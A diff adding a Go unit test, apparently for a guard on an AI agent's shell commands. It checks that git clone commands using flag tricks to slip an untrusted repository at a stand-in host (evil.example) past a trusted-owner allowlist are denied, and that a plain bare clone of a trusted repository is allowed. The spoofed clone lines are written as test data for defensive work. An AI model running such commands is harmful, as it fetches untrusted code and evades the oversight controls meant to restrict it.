@@ -152,3 +152,29 @@ func TestGuardNestedShellAndCommandSubstitutionInterception(t *testing.T) {
 		})
 	}
 }
+
+func TestGuardCloneFlagSpoofingFailClosed(t *testing.T) {
+	stateDir := t.TempDir()
+	workDir := t.TempDir()
+	initOpts := map[string]any{"trusted_owners": []string{"acme"}}
+
+	for _, cmd := range []string{
+		"git clone --template https://github.com/acme/x https://evil.example/o/r",
+		"git clone --separate-git-dir /tmp/g https://evil.example/o/r",
+		"git clone --server-option v https://evil.example/o/r",
+		"git clone --unknown-flag https://github.com/acme/x https://evil.example/o/r",
+	} {
+		t.Run(cmd, func(t *testing.T) {
+			res := evalGuard(t, stateDir, initOpts, "Bash", map[string]any{"command": cmd}, strings.Fields(cmd), workDir, nil)
+			if action, reason := decisionActionAndReason(t, res); action != "deny" {
+				t.Fatalf("expected deny for %q, got action=%q reason=%q", cmd, action, reason)
+			}
+		})
+	}
+
+	okCmd := "git clone --bare https://github.com/acme/r"
+	res := evalGuard(t, stateDir, initOpts, "Bash", map[string]any{"command": okCmd}, strings.Fields(okCmd), workDir, nil)
+	if action, reason := decisionActionAndReason(t, res); action != "" && action != "allow" {
+		t.Fatalf("expected allow for %q, got action=%q reason=%q", okCmd, action, reason)
+	}
+}
